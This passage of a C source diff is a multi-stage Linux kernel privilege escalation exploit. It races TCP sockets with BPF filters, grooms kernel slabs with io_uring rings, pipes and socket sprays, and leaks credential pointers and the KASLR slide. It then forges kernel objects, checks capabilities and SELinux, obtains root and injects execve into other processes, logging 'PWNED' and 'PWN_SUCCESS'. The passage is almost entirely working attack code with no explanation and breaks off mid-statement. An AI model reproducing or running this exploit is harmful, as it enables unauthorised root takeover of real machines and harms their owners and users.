+			for (i = 0; i < sizeof(preferred) /
+					     sizeof(preferred[0]); i++) {
+				if (!strcmp(name, preferred[i])) {
+					matched = 1;
+					break;
+				}
+			}
+			if (pass == 0 && !matched)
+				continue;
+			if (pass == 1 && matched)
+				continue;
+			fprintf(stderr,
+				"STEPPTRACE try pid=%d name=%s cmd=%s\n",
+				(int)pid, name, cmdline);
+			fflush(stderr);
+			if (pwn_inject_execve(pid, argv[0], argv) == 0) {
+				usleep(300000);
+				if (access(pwn_marker_path, R_OK) == 0) {
+					fprintf(stderr,
+						"PWNED pid=%d name=%s\n",
+						(int)pid, name);
+					fflush(stderr);
+					closedir(directory);
+					return 0;
+				}
+			}
+		}
+		closedir(directory);
+	}
+	return -1;
+}
+
+static void step_handler(int sig) { (void)sig; step_go = 1; }
+
+static void wait_step(const char *name)
+{
+	fprintf(stderr, "STEPWAIT %s\n", name);
+	fflush(stderr);
+	fsync(1);
+	fsync(2);
+	step_go = 0;
+	while (!step_go)
+		(void)pause();
+	fprintf(stderr, "STEPGO %s\n", name);
+	fflush(stderr);
+}
+
+static struct sock_filter *step_build_filter(unsigned int pay_count,
+					     unsigned int *length)
+{
+	unsigned int total = pay_count + 16U;
+	unsigned int index = 0, jump_over_hot, classifier;
+	struct sock_filter *p = calloc(total, sizeof(*p));
+
+	if (!p)
+		return NULL;
+	p[index++] = (struct sock_filter){ BPF_LD | BPF_B | BPF_ABS, 0, 0, 12 };
+	p[index++] = (struct sock_filter){ BPF_ALU | BPF_RSH | BPF_K, 0, 0, 4 };
+	p[index++] = (struct sock_filter){ BPF_ALU | BPF_LSH | BPF_K, 0, 0, 2 };
+	p[index++] = (struct sock_filter){ BPF_MISC | BPF_TAX, 0, 0, 0 };
+	p[index++] = (struct sock_filter){ BPF_LD | BPF_W | BPF_LEN, 0, 0, 0 };
+	p[index++] = (struct sock_filter){ BPF_JMP | BPF_JGT | BPF_X, 1, 0, 0 };
+	p[index++] = (struct sock_filter){ BPF_RET | BPF_K, 0, 0, UINT32_MAX };
+	p[index++] = (struct sock_filter){ BPF_LD | BPF_B | BPF_IND, 0, 0, 0 };
+	p[index++] = (struct sock_filter){ BPF_JMP | BPF_JEQ | BPF_K, 1, 0,
+					   (uint32_t)'P' };
+	jump_over_hot = index++;
+	for (unsigned int i = 0; i < pay_count; i++)
+		p[index++] = (struct sock_filter){
+			BPF_LD | BPF_W | BPF_ABS, 0, 0,
+			SKF_AD_OFF + SKF_AD_PAY_OFFSET };
+	p[index++] = (struct sock_filter){ BPF_MISC | BPF_TXA, 0, 0, 0 };
+	p[index++] = (struct sock_filter){ BPF_ALU | BPF_ADD | BPF_K, 0, 0, 1 };
+	p[index++] = (struct sock_filter){ BPF_RET | BPF_A, 0, 0, 0 };
+	classifier = index;
+	p[jump_over_hot] = (struct sock_filter){
+		BPF_JMP | BPF_JA, 0, 0,
+		(uint32_t)(classifier - jump_over_hot - 1U) };
+	p[index++] = (struct sock_filter){ BPF_JMP | BPF_JEQ | BPF_K, 0, 1,
+					   (uint32_t)'L' };
+	p[index++] = (struct sock_filter){ BPF_RET | BPF_K, 0, 0, 0 };
+	p[index++] = (struct sock_filter){ BPF_RET | BPF_K, 0, 0, UINT32_MAX };
+	if (index != total) {
+		free(p);
+		return NULL;
+	}
+	*length = total;
+	return p;
+}
+
+static int cpu_usable(int cpu)
+{
+	cpu_set_t set;
+	CPU_ZERO(&set);
+	CPU_SET(cpu, &set);
+	return sched_setaffinity(0, sizeof(set), &set) == 0;
+}
+
+static int choose_cpu(const int *preference, int count, bool used[8])
+{
+	for (int i = 0; i < count; i++) {
+		int cpu = preference[i];
+		if (cpu < 0 || cpu >= 8 || used[cpu] || !cpu_usable(cpu))
+			continue;
+		used[cpu] = true;
+		return cpu;
+	}
+	return -1;
+}
+
+static bool stage_a_post_root(struct full_leak_stage *stage, int q_cpu)
+{
+	struct sockaddr unspecified = { .sa_family = AF_UNSPEC };
+	struct linger abortive = { .l_onoff = 1, .l_linger = 0 };
+	unsigned int unacked = UINT_MAX;
+	unsigned int i, plain_made = 0, attached_made = 0, topup_made = 0;
+	unsigned int pipes_made = 0, pipes_resized = 0, pipe_after = 0;
+	unsigned long k2_active = 0, k2_num = 0, k2_prev = 0;
+	int queued = 0, error_number, thread_error;
+	int prefill_error = 0, attach_error = 0, primary = -1, topup_error = 0;
+	int pipe_error = 0, pipe_outputs = 0, pipe_saw_increase = 0;
+	int pipe_fds[CRED_BOUNDARY_PIPES][2];
+	bool pipe_boundary_full = false;
+	uint64_t prefill_ns, lqueued_ns, lconsumed_ns, ack_ns, rings_ns;
+	uint64_t scan_ns;
+	unsigned char page[2048];
+	ssize_t received;
+	uint64_t cred_value = 0;
+	uint64_t rings_value = 0, sqes_value = 0, sqdata_value = 0;
+	uint64_t work1_value = 0, work2_value = 0;
+	uint64_t slide = 0;
+	bool cred_valid;
+
+	memset(page, 0, sizeof(page));
+	error_number = pin_current_thread(q_cpu);
+	{
+		struct tcp_info ti;
+		socklen_t ti_len = sizeof(ti);
+		int cpu = sched_getcpu();
+		int ti_rc;
+		int q_queued = -1;
+		memset(&ti, 0, sizeof(ti));
+		ti_rc = getsockopt(stage->race.q_fd, IPPROTO_TCP, TCP_INFO,
+				   &ti, &ti_len);
+		(void)ioctl(stage->race.q_fd, FIONREAD, &q_queued);
+		fprintf(stderr,
+			"STEPINFO q_fd=%d victim_fd=%d aux_rx=%d q_cpu=%d pin=%d cpu=%d ti_rc=%d state=%u unacked=%u sacked=%u lost=%u retrans=%u notsent=%u snd_wnd=%u cwnd=%u q_queued=%d rcv_ooo=%u\n",
+			stage->race.q_fd, stage->race.victim_fd, stage->aux.rx,
+			q_cpu, error_number, cpu, ti_rc,
+			(unsigned int)ti.tcpi_state,
+			(unsigned int)ti.tcpi_unacked,
+			(unsigned int)ti.tcpi_sacked,
+			(unsigned int)ti.tcpi_lost,
+			(unsigned int)ti.tcpi_retrans,
+			(unsigned int)ti.tcpi_notsent_bytes,
+			(unsigned int)ti.tcpi_snd_wnd,
+			(unsigned int)ti.tcpi_snd_cwnd,
+			q_queued, (unsigned int)ti.tcpi_rcv_ooopack);
+	}
+	fflush(stderr);
+	fsync(1);
+	fsync(2);
+	primary = cred_uring_setup(IORING_SETUP_SQPOLL, 0);
+	if (primary < 0)
+		distinct_quarantine("cred io_uring primary setup failed", false);
+	cred_uring_primary = primary;
+	if (cred_uring_keep(primary) != 0)
+		distinct_quarantine("cred io_uring primary fd store failed", false);
+	for (i = 0; i < CRED_URING_PREFILL_PLAIN; i++) {
+		int fd = cred_uring_setup(0, 0);
+
+		if (fd < 0) {
+			prefill_error = errno;
+			break;
+		}
+		if (cred_uring_keep(fd) != 0) {
+			prefill_error = EMFILE;
+			break;
+		}
+		plain_made++;
+	}
+	if (prefill_error == 0) {
+		for (i = 0; i < 512U; i++) {
+			int fd = cred_uring_setup(0, 0);
+
+			if (fd < 0) {
+				prefill_error = errno;
+				break;
+			}
+			if (cred_uring_keep(fd) != 0) {
+				prefill_error = EMFILE;
+				break;
+			}
+			topup_made++;
+		}
+	}
+	cred_read_kmalloc2k_stats(&k2_active, &k2_num);
+	fprintf(stderr,
+		"STEPPREFILL primary=%d plain=%u topup=%u fds=%u active=%lu num=%lu free=%ld error=%d\n",
+		primary, plain_made, topup_made, cred_uring_fds_made,
+		k2_active, k2_num,
+		(long)k2_num - (long)k2_active, prefill_error);
+	fflush(stderr);
+	fsync(1);
+	fsync(2);
+	if (prefill_error != 0)
+		distinct_quarantine("cred io_uring prefill failed", false);
+	for (i = 0; i < CRED_BOUNDARY_PIPES; i++) {
+		if (pipe(pipe_fds[i]) != 0) {
+			pipe_error = errno;
+			break;
+		}
+		pipes_made++;
+	}
+	if (setsockopt(stage->race.q_fd, SOL_SOCKET, SO_LINGER, &abortive,
+		       sizeof(abortive)) != 0)
+		distinct_quarantine("step leak Q linger setup failed", false);
+	if (close(stage->race.q_fd) != 0) {
+		stage->race.q_fd = -1;
+		distinct_quarantine("step leak Q close failed", false);
+	}
+	stage->race.q_fd = -1;
+	atomic_store_explicit(&stage->aux_argument.phase, 1,
+			      memory_order_release);
+	distinct_futex_wake(&stage->aux_argument.phase);
+	{
+		uint64_t b_deadline =
+			deadline_after_ms(BARRIER_TIMEOUT_MS);
+
+		while (atomic_load_explicit(&stage->aux_argument.b_done,
+					    memory_order_acquire) == 0) {
+			if (interrupted != 0 ||
+			    monotonic_ns() >= b_deadline) {
+				distinct_quarantine(
+					"step leak aux B wait failed", false);
+			}
+			(void)sched_yield();
+		}
+		error_number = atomic_load_explicit(
+			&stage->aux_argument.error, memory_order_acquire);
+		if (error_number != 0)
+			distinct_quarantine("step leak aux B send failed",
+					    false);
+	}
+	atomic_store_explicit(&stage->aux_argument.release, 1,
+			      memory_order_release);
+	distinct_futex_wake(&stage->aux_argument.release);
+	fprintf(stderr, "STEPMARK aux_b_done\n");
+	{
+		unsigned int aux_ooo = 0, aux_rmem = 0, aux_bl = 0;
+		int ooo_rc = read_ooo_packets(stage->aux.rx, &aux_ooo);
+		int mem_rc = read_socket_meminfo(stage->aux.rx, &aux_rmem,
+						   &aux_bl);
+		fprintf(stderr,
+			"STEPAUX ooo_rc=%d aux_ooo=%u mem_rc=%d aux_rmem=%u aux_bl=%u\n",
+			ooo_rc, aux_ooo, mem_rc, aux_rmem, aux_bl);
+	}
+	fflush(stderr);
+	fsync(1);
+	fsync(2);
+	usleep(20000);
+	{
+		struct tcp_info groom_info;
+		socklen_t groom_size = sizeof(groom_info);
+		size_t groom_sent;
+		unsigned int groom_unacked = 0, groom_notsent = 0;
+		unsigned int groom_sacked = 0;
+
+		groom_sent = cred_groom_fclone_slab(
+			cred_groom.tx, 4U * 1024U * 1024U);
+		memset(&groom_info, 0, sizeof(groom_info));
+		if (getsockopt(cred_groom.tx, IPPROTO_TCP, TCP_INFO,
+			       &groom_info, &groom_size) == 0) {
+			groom_unacked = groom_info.tcpi_unacked;
+			groom_notsent = groom_info.tcpi_notsent_bytes;
+			groom_sacked = groom_info.tcpi_sacked;
+		}
+		fprintf(stderr,
+			"STEPGROOM sent=%zu unacked=%u notsent=%u sacked=%u\n",
+			groom_sent, groom_unacked, groom_notsent,
+			groom_sacked);
+		fflush(stderr);
+		fsync(1);
+		fsync(2);
+		if (groom_sent == 0)
+			distinct_quarantine("cred fclone grooming failed",
+					    false);
+	}
+
+	thread_error = pthread_join(stage->aux_thread, NULL);
+	if (thread_error != 0)
+		distinct_quarantine("step leak aux join failed", false);
+	stage->aux_joined = true;
+	if (connect(stage->race.victim_fd, &unspecified,
+		    sizeof(unspecified)) != 0)
+		distinct_quarantine("step leak victim purge failed", false);
+	fprintf(stderr, "STEPMARK victim_purged\n");
+	fflush(stderr);
+	prefill_ns = monotonic_ns();
+	if (detach_filter(stage->aux.rx) != 0)
+		distinct_quarantine("step leak filter detach failed", false);
+	if (cred_wait_queued_fast(stage->aux.rx,
+				  (int)(FULL_LEAK_LOST_SIZE +
+					FULL_LEAK_AUX_B_SIZE),
+				  deadline_after_ms(RETRANSMIT_TIMEOUT_MS),
+				  &queued) != 0)
+		distinct_quarantine("step leak retransmit failed", false);
+	lqueued_ns = monotonic_ns();
+	cred_read_kmalloc2k_stats(&k2_active, &k2_num);
+	k2_prev = k2_num;
+	for (i = 0; i < pipes_made; i++) {
+		int output = fcntl(pipe_fds[i][1], F_SETPIPE_SZ,
+				   CRED_BOUNDARY_PIPE_SIZE);
+
+		if (output != (int)CRED_BOUNDARY_PIPE_SIZE) {
+			pipe_error = errno != 0 ? errno : EINVAL;
+			break;
+		}
+		pipe_outputs++;
+		pipes_resized++;
+		cred_read_kmalloc2k_stats(&k2_active, &k2_num);
+		if (k2_num > k2_prev) {
+			pipe_saw_increase = 1;
+			pipe_after = 0;
+		} else if (pipe_saw_increase != 0) {
+			pipe_after++;
+			if (pipe_after == 15U) {
+				pipe_boundary_full = true;
+				break;
+			}
+		}
+		k2_prev = k2_num;
+	}
+	fprintf(stderr,
+		"STEPPIPE made=%u resized=%u outputs=%d inc=%d after=%u full=%d error=%d active=%lu num=%lu\n",
+		pipes_made, pipes_resized, pipe_outputs, pipe_saw_increase,
+		pipe_after, pipe_boundary_full ? 1 : 0, pipe_error,
+		k2_active, k2_num);
+	fflush(stderr);
+	fsync(1);
+	fsync(2);
+	if (set_integer_option(stage->aux.rx, IPPROTO_IP, IP_MINTTL, 200) != 0)
+		distinct_quarantine("step leak reset shield failed", false);
+	if (cred_consume_exact(stage->aux.rx, FULL_LEAK_LOST_SIZE) != 0)
+		distinct_quarantine("step leak L consume failed", false);
+	lconsumed_ns = monotonic_ns();
+	if (cred_wait_acked_fast(stage->aux.tx,
+				 deadline_after_ms(2000),
+				 &unacked) != 0)
+		distinct_quarantine("step leak cumulative ACK failed", false);
+	ack_ns = monotonic_ns();
+	for (i = 0; i < CRED_URING_POST_ATTACHED; i++) {
+		int fd = cred_uring_setup(IORING_SETUP_SQPOLL |
+					  IORING_SETUP_ATTACH_WQ,
+					  (unsigned int)primary);
+
+		if (fd < 0) {
+			attach_error = errno;
+			break;
+		}
+		if (cred_uring_keep(fd) != 0) {
+			attach_error = EMFILE;
+			break;
+		}
+		cred_post_fds[cred_post_fds_made++] = fd;
+		attached_made++;
+	}
+	rings_ns = monotonic_ns();
+	errno = 0;
+	received = recv(stage->aux.rx, page, 2047,
+			MSG_PEEK | MSG_DONTWAIT);
+	scan_ns = monotonic_ns();
+#define STAGEA_PAGE(off) ((size_t)(off) - 1U)
+	{
+		uint32_t off;
+		off = g_profile.io_ring_ctx_sq_creds_off;
+		if (received >= (ssize_t)(off + 8U))
+			memcpy(&cred_value, page + STAGEA_PAGE(off), sizeof(cred_value));
+		off = g_profile.io_ring_ctx_rings_off;
+		if (received >= (ssize_t)(off + 8U))
+			memcpy(&rings_value, page + STAGEA_PAGE(off), sizeof(rings_value));
+		off = g_profile.io_ring_ctx_sqes_off;
+		if (received >= (ssize_t)(off + 8U))
+			memcpy(&sqes_value, page + STAGEA_PAGE(off), sizeof(sqes_value));
+		off = g_profile.io_ring_ctx_sqdata_off;
+		if (received >= (ssize_t)(off + 8U))
+			memcpy(&sqdata_value, page + STAGEA_PAGE(off), sizeof(sqdata_value));
+		off = g_profile.io_ring_ctx_work1_off;
+		if (received >= (ssize_t)(off + 8U))
+			memcpy(&work1_value, page + STAGEA_PAGE(off), sizeof(work1_value));
+		off = g_profile.io_ring_ctx_work2_off;
+		if (received >= (ssize_t)(off + 8U))
+			memcpy(&work2_value, page + STAGEA_PAGE(off), sizeof(work2_value));
+	}
+	if (work1_value != 0)
+		slide = work1_value - g_profile.sym_io_rsrc_put_work;
+	cred_valid = received >= (ssize_t)(g_profile.io_ring_ctx_sq_creds_off + 8U) &&
+		     cred_value >= g_profile.kernel_va_min &&
+		     cred_value < g_profile.kernel_va_max &&
+		     (cred_value & 7U) == 0;
+	fprintf(stderr,
+		"STEPTIMING prefill_to_lqueued=%llu lqueued_to_lconsumed=%llu lconsumed_to_ack=%llu ack_to_rings=%llu rings_to_scan=%llu\n",
+		(unsigned long long)(lqueued_ns - prefill_ns),
+		(unsigned long long)(lconsumed_ns - lqueued_ns),
+		(unsigned long long)(ack_ns - lconsumed_ns),
+		(unsigned long long)(rings_ns - ack_ns),
+		(unsigned long long)(scan_ns - rings_ns));
+	fprintf(stderr,
+		"STEPRING primary=%d fds=%u plain=%u attached=%u attach_error=%d\n",
+		primary, cred_uring_fds_made, plain_made, attached_made,
+		attach_error);
+	fprintf(stderr, "STEPSCAN received=%zd errno=%d raw=0x%llx\n",
+		received, errno, (unsigned long long)cred_value);
+	fprintf(stderr, "STEPCRED sq_creds=0x%llx valid=%d\n",
+		(unsigned long long)cred_value, cred_valid ? 1 : 0);
+	fprintf(stderr,
+		"STAGEA rings=0x%llx sqes=0x%llx sqdata=0x%llx work1=0x%llx work2=0x%llx slide=0x%llx slide_ok=%d\n",
+		(unsigned long long)rings_value,
+		(unsigned long long)sqes_value,
+		(unsigned long long)sqdata_value,
+		(unsigned long long)work1_value,
+		(unsigned long long)work2_value,
+		(unsigned long long)slide,
+		(slide != 0 && (slide & (g_profile.slide_align - 1U)) == 0 &&
+		 slide < g_profile.slide_max) ? 1 : 0);
+	fprintf(stderr, "STAGEA post_fds=%u\n", cred_post_fds_made);
+	{
+		bool slide_ok = slide != 0 &&
+			(slide & (g_profile.slide_align - 1U)) == 0 &&
+			slide < g_profile.slide_max &&
+			work2_value == work1_value + 8U;
+		bool addresses_ok = rings_value >= g_profile.kernel_va_min &&
+			rings_value < g_profile.kernel_va_max &&
+			sqes_value >= g_profile.kernel_va_min &&
+			sqes_value < g_profile.kernel_va_max &&
+			(sqes_value & (g_profile.page_size - 1U)) == 0 &&
+			cred_post_fds_made >= 16U;
+		bool ok = cred_valid && slide_ok && addresses_ok &&
+			received >= (ssize_t)(g_profile.io_ring_ctx_work2_off + 8U);
+
+		if (!ok) {
+			fprintf(stderr,
+				"STAGEA_INVALID cred=%d slide=%d addr=%d recv=%zd fds=%u\n",
+				cred_valid, slide_ok, addresses_ok, received,
+				cred_post_fds_made);
+			fflush(stderr);
+			fsync(1);
+			fsync(2);
+			distinct_quarantine("stage A leak invalid", true);
+			return false;
+		}
+		stage_a_cred = cred_value;
+		stage_a_sqes = sqes_value;
+		stage_a_slide = slide;
+		if (!stage_a_prepare_control_page()) {
+			fprintf(stderr, "STAGEA page prepare failed\n");
+			fflush(stderr);
+			fsync(1);
+			fsync(2);
+			distinct_quarantine("stage A page prepare failed", true);
+			return false;
+		}
+	}
+	stage_a_done = true;
+	fprintf(stderr, "STAGEA_READY cred=0x%llx sqes=0x%llx slide=0x%llx\n",
+		(unsigned long long)stage_a_cred,
+		(unsigned long long)stage_a_sqes,
+		(unsigned long long)stage_a_slide);
+	fflush(stderr);
+	fsync(1);
+	fsync(2);
+	return true;
+}
+
+static void stage_b_post_root(struct full_leak_stage *stage, int q_cpu)
+{
+	struct sockaddr unspecified = { .sa_family = AF_UNSPEC };
+	struct linger abortive = { .l_onoff = 1, .l_linger = 0 };
+	int queued = 0;
+	unsigned int unacked = UINT_MAX;
+	unsigned long total_read = 0, f_active = 0, f_num = 0, f_slabs = 0;
+	int error_number, thread_error;
+	uint64_t lqueued_ns, lconsumed_ns, ack_ns;
+	unsigned int i, total_chunks;
+	int unix_pair[2] = { -1, -1 };
+	int large_buffer = 16 << 20;
+	int spray_sent = 0;
+	unsigned char spray_message[20096];
+	uint64_t cap_effective_value = 0;
+	int enforcing_value = 0;
+
+	error_number = pin_current_thread(q_cpu);
+	fprintf(stderr, "STEPBINFO q_fd=%d victim_fd=%d aux_rx=%d q_cpu=%d pin=%d\n",
+		stage->race.q_fd, stage->race.victim_fd, stage->aux.rx,
+		q_cpu, error_number);
+	fflush(stderr);
+
+	if (setsockopt(stage->race.q_fd, SOL_SOCKET, SO_LINGER, &abortive,
+		       sizeof(abortive)) != 0)
+		distinct_quarantine("stage B Q linger setup failed", false);
+	if (close(stage->race.q_fd) != 0) {
+		stage->race.q_fd = -1;
+		distinct_quarantine("stage B Q close failed", false);
+	}
+	stage->race.q_fd = -1;
+
+	atomic_store_explicit(&stage->aux_argument.phase, 1,
+			      memory_order_release);
+	distinct_futex_wake(&stage->aux_argument.phase);
+	{
+		uint64_t b_deadline = deadline_after_ms(BARRIER_TIMEOUT_MS);
+
+		while (atomic_load_explicit(&stage->aux_argument.b_done,
+					    memory_order_acquire) == 0) {
+			if (interrupted != 0 || monotonic_ns() >= b_deadline)
+				distinct_quarantine("stage B aux B wait failed",
+						    false);
+			(void)sched_yield();
+		}
+		error_number = atomic_load_explicit(
+			&stage->aux_argument.error, memory_order_acquire);
+		if (error_number != 0)
+			distinct_quarantine("stage B aux B send failed",
+					    false);
+	}
+	atomic_store_explicit(&stage->aux_argument.release, 1,
+			      memory_order_release);
+	distinct_futex_wake(&stage->aux_argument.release);
+	{
+		unsigned int aux_ooo = 0;
+		int ooo_rc = read_ooo_packets(stage->aux.rx, &aux_ooo);
+
+		fprintf(stderr, "STEPBAUX ooo_rc=%d aux_ooo=%u\n",
+			ooo_rc, aux_ooo);
+		fflush(stderr);
+	}
+	thread_error = pthread_join(stage->aux_thread, NULL);
+	if (thread_error != 0)
+		distinct_quarantine("stage B aux join failed", false);
+	stage->aux_joined = true;
+
+	if (detach_filter(stage->aux.rx) != 0)
+		distinct_quarantine("stage B filter detach failed", false);
+	if (cred_wait_queued_fast(stage->aux.rx,
+				  (int)(FULL_LEAK_LOST_SIZE +
+					FULL_LEAK_AUX_B_SIZE),
+				  deadline_after_ms(RETRANSMIT_TIMEOUT_MS),
+				  &queued) != 0)
+		distinct_quarantine("stage B L delivery failed", false);
+	lqueued_ns = monotonic_ns();
+	if (set_integer_option(stage->aux.rx, IPPROTO_IP, IP_MINTTL, 200) != 0)
+		distinct_quarantine("stage B reset shield failed", false);
+	if (cred_consume_exact(stage->aux.rx, FULL_LEAK_LOST_SIZE) != 0)
+		distinct_quarantine("stage B L consume failed", false);
+	lconsumed_ns = monotonic_ns();
+	if (cred_wait_acked_fast(stage->aux.tx, deadline_after_ms(2000),
+				 &unacked) != 0)
+		distinct_quarantine("stage B ACK wait failed", false);
+	ack_ns = monotonic_ns();
+	if (cred_consume_exact(stage->aux.rx, FULL_LEAK_AUX_B_SIZE) != 0)
+		distinct_quarantine("stage B B2 consume failed", false);
+	fprintf(stderr,
+		"STEPB2_GONE lqueued=%llu lconsumed=%llu ack=%llu unacked=%u q_queued_force=%u\n",
+		(unsigned long long)lqueued_ns,
+		(unsigned long long)lconsumed_ns,
+		(unsigned long long)ack_ns, unacked, queued);
+	fflush(stderr);
+
+	/* Bring the fclone cache to a large transient peak, then release it so
+	 * the order-2 slab containing B2 is likely returned to the buddy. */
+	if (!stage_b_holder_open || stage_b_holder.tx < 0) {
+		fprintf(stderr, "STEPBCHURN holder missing\n");
+		fflush(stderr);
+	} else {
+		total_chunks = (unsigned int)stage_b_prefill_chunks;
+		while (total_chunks < 128U) {
+			ssize_t sent = send(stage_b_holder.tx,
+					    stage_b_prefill_buf,
+					    sizeof(stage_b_prefill_buf),
+					    MSG_DONTWAIT | MSG_NOSIGNAL);
+			if (sent != (ssize_t)sizeof(stage_b_prefill_buf))
+				break;
+			total_chunks++;
+			stage_b_prefill_bytes += sizeof(stage_b_prefill_buf);
+		}
+		if (stage_b_holder.rx >= 0)
+			(void)setsockopt(stage_b_holder.rx, SOL_SOCKET,
+					 SO_RCVBUF, &large_buffer,
+					 sizeof(large_buffer));
+		for (i = 0; i < 20000U; i++) {
+			ssize_t received;
+
+			if (total_read >= stage_b_prefill_bytes)
+				break;
+			received = recv(stage_b_holder.rx,
+					stage_b_prefill_buf,
+					sizeof(stage_b_prefill_buf),
+					MSG_DONTWAIT);
+			if (received > 0) {
+				total_read += (unsigned long)received;
+				continue;
+			}
+			if (received == 0)
+				break;
+			if (errno == EINTR)
+				continue;
+			if (errno != EAGAIN && errno != EWOULDBLOCK)
+				break;
+			usleep(1000);
+		}
+		if (stage_b_holder.tx >= 0)
+			close(stage_b_holder.tx);
+		if (stage_b_holder.rx >= 0)
+			close(stage_b_holder.rx);
+		fprintf(stderr,
+			"STEPBCHURN chunks=%u bytes=%lu read=%lu read_done=%d\n",
+			total_chunks, stage_b_prefill_bytes, total_read,
+			total_read >= stage_b_prefill_bytes ? 1 : 0);
+		fflush(stderr);
+		stage_b_holder.tx = -1;
+		stage_b_holder.rx = -1;
+		stage_b_holder_open = 0;
+		stage_b_prefill_bytes = 0;
+		stage_b_prefill_chunks = 0;
+		stage_b_prefill_triggered = 0;
+	}
+	read_fclone_stats(&f_active, &f_num, &f_slabs);
+	fprintf(stderr, "STEPFCLONE after_release active=%lu num=%lu slabs=%lu\n",
+		f_active, f_num, f_slabs);
+	fflush(stderr);
+	usleep(20000);
+
+	if (socketpair(AF_UNIX, SOCK_STREAM, 0, unix_pair) != 0)
+		distinct_quarantine("stage B socketpair failed", false);
+	{
+		int sndbuf = 16 << 20;
+
+		(void)setsockopt(unix_pair[0], SOL_SOCKET, SO_SNDBUF,
+				 &sndbuf, sizeof(sndbuf));
+	}
+	memset(spray_message, 0, sizeof(spray_message));
+	for (i = 0; i < 32U; i++) {
+		size_t base = 3712U + 512U * i;
+		uint64_t c_addr = stage_a_sqes + PWN_FAKE_C_OFF;
+
+		fake_put_u64(spray_message, base + 0x10U, c_addr);
+		fake_put_u64(spray_message, base + 0x100U, c_addr);
+	}
+	for (i = 0; i < 512U; i++) {
+		ssize_t sent = send(unix_pair[0], spray_message,
+				    sizeof(spray_message),
+				    MSG_DONTWAIT | MSG_NOSIGNAL);
+		if (sent != (ssize_t)sizeof(spray_message))
+			break;
+		spray_sent++;
+	}
+	fprintf(stderr, "STEPSPRAY sent=%d\n", spray_sent);
+	fflush(stderr);
+	usleep(2000);
+
+	fprintf(stderr, "STEPBTRIGGER\n");
+	fflush(stderr);
+	if (connect(stage->race.victim_fd, &unspecified,
+		    sizeof(unspecified)) != 0)
+		fprintf(stderr, "STEPBTRIGGER connect_errno=%d\n", errno);
+	(void)pwn_read_self_caps(&cap_effective_value, &enforcing_value);
+	fprintf(stderr,
+		"STEPCAPS cap_eff=0x%llx selinux_enforce=%d\n",
+		(unsigned long long)cap_effective_value, enforcing_value);
+	fflush(stderr);
+	if (cap_effective_value != 0 && enforcing_value == 0) {
+		fprintf(stderr, "STEPROOT_BEGIN method=%s\n", g_profile.root_method);
+		fflush(stderr);
+		if (uar_deliver_root() == 0) {
+			fprintf(stderr, "PWN_SUCCESS\n");
+			fflush(stdout);
+			fflush(stderr);
+			fsync(1);
+			fsync(2);
+			exit(0);
+		}
+	}
+	fprintf(stderr, "PWN_FAILED cap=0x%llx enforce=%d\n",
+		(unsigned long long)cap_effective_value, enforcing_value);
+	{
+		char line[160];
+		snprintf(line, sizeof(line), "PWN_FAILED cap=0x%llx enforce=%d",
+			 (unsigned long long)cap_effective_value, enforcing_value);
+		tool_log_flat(line);
+	}
+	fflush(stderr);
+	fsync(1);
+	fsync(2);
+	exit(3);
+}
+
+int uar_stage_run(void)
+{
+	static const int old_pref[] = { 2, 0, 1, 3, 4, 5, 6, 7 };
+	static const int morph_pref[] = { 3, 1, 0, 2, 4, 5, 6, 7 };
+	static const int v_pref[] = { 6, 4, 5, 7, 3, 2, 1, 0 };
+	static const int q_pref[] = { 4, 6, 5, 7, 3, 2, 1, 0 };
+	static unsigned char old_payload[65000];
+	struct distinct_config base_config;
+	struct sock_filter *filter;
+	unsigned int filter_len = 0;
+	struct sigaction step_action;
+
+	setvbuf(stdout, NULL, _IONBF, 0);
+	setvbuf(stderr, NULL, _IONBF, 0);
+	install_signal_handlers();
+	memset(&step_action, 0, sizeof(step_action));
+	step_action.sa_handler = step_handler;
+	sigemptyset(&step_action.sa_mask);
+	sigaction(SIGUSR1, &step_action, NULL);
+	global_deadline_ns = monotonic_ns() + UINT64_C(3600000000000);
+	memset(old_payload, 'A', sizeof(old_payload));
+	old_payload[0] = 'P';
+	lab_old_payload = old_payload;
+	lab_old_payload_len = sizeof(old_payload);
+	filter = step_build_filter(600U, &filter_len);
+	if (!filter) {
+		fprintf(stderr, "STEP filter allocation failed\n");
+		for (;;) pause();
+	}
+	lab_filter_len = filter_len;
+	{
+		struct sock_filter *drop_filter;
+		unsigned int drop_index;
+		int groom_error;
+
+		drop_filter = calloc(filter_len, sizeof(*drop_filter));
+		if (drop_filter == NULL) {
+			fprintf(stderr, "STEP drop filter allocation failed\n");
+			for (;;)
+				pause();
+		}
+		for (drop_index = 0; drop_index < filter_len; drop_index++) {
+			drop_filter[drop_index] = (struct sock_filter){
+				BPF_RET | BPF_K, 0, 0, 0
+			};
+		}
+		groom_error = make_aux_pair(drop_filter, &cred_groom);
+		free(drop_filter);
+		if (groom_error != 0) {
+			fprintf(stderr,
+				"STEP groom pair setup failed errno=%d\n",
+				groom_error);
+			for (;;)
+				pause();
+		}
+		{
+			int send_buffer = 8 * 1024 * 1024;
+
+			(void)setsockopt(cred_groom.tx, SOL_SOCKET,
+					 SO_SNDBUF, &send_buffer,
+					 sizeof(send_buffer));
+		}
+		fprintf(stderr,
+			"STEPGROOM_READY tx=%d rx=%d\n",
+			cred_groom.tx, cred_groom.rx);
+		fflush(stderr);
+	}
+	memset(&base_config, 0, sizeof(base_config));
+	base_config.attempts = FULL_GATE_ATTEMPTS_PER_STAGE;
+	base_config.lead_ns = 0U;
+	base_config.q_lag_ns = 2000U;
+	base_config.v_lag_ns = 0U;
+	base_config.x_divs = 0U;
+	printf("STEPPID %d\n", (int)getpid());
+	printf("STEP filter_len=%u uid=%u\n", filter_len, (unsigned int)getuid());
+	fflush(stdout);
+
+	static const unsigned int step_delays[] = {
+		40U, 44U, 48U, 52U, 56U, 60U, 64U, 68U,
+		72U, 76U, 80U, 84U, 88U, 96U, 104U, 112U,
+		44U, 48U, 52U, 56U, 60U, 64U, 68U, 72U,
+		76U, 80U, 84U, 48U, 56U, 64U, 72U, 80U
+	};
+	memset(stage_b_prefill_buf, 'X', sizeof(stage_b_prefill_buf));
+	{
+		const char *passes_text = getenv("UHIDROOT_UAR_PASSES");
+		const char *payload_text = getenv("UHIDROOT_ROOT_PAYLOAD");
+		const char *marker_text = getenv("UHIDROOT_MARKER_PATH");
+		pwn_pass_count = g_profile.uar_passes;
+		if (passes_text != NULL) {
+			unsigned long requested = strtoul(passes_text, NULL, 10);
+			if (requested >= 1U && requested <= 8U)
+				pwn_pass_count = (unsigned int)requested;
+		}
+		if (payload_text != NULL && payload_text[0] != 0 &&
+		    strlen(payload_text) < sizeof(pwn_payload_path))
+			snprintf(pwn_payload_path, sizeof(pwn_payload_path), "%s",
